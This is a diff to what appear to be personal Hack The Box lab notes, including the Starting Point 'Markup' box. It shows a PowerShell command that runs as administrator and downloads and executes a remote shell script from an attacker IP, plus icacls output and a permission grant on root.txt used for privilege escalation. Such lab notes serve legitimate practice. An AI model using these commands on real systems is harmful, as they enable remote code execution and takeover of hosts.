@@ -17,7 +17,18 @@ $creds = New-Object System.Management.Automation.PSCredential('administrator',$p
 Start-Process -FilePath "powershell" -argumentlist "IEX(New-Object Net.webClient).downloadString('http://10.10.16.9/shell2.ps1')" -Credential $creds
 ```
 
-# Chmod +r roo.txt
+# icals on interestings
+### icals job.bat 
+https://app.hackthebox.com/starting-point Markup
+```
+TY\SYSTEM:(I)(F)
+        BUILTIN\Administrators:(I)(F)
+        BUILTIN\Users:(I)(RX)
+
+Successfully processed 1 files; Failed processing 0 files
+```
+
+### Chmod +r roo.txt
 ```
 icacls root.txt /grant alfred:F
 ```
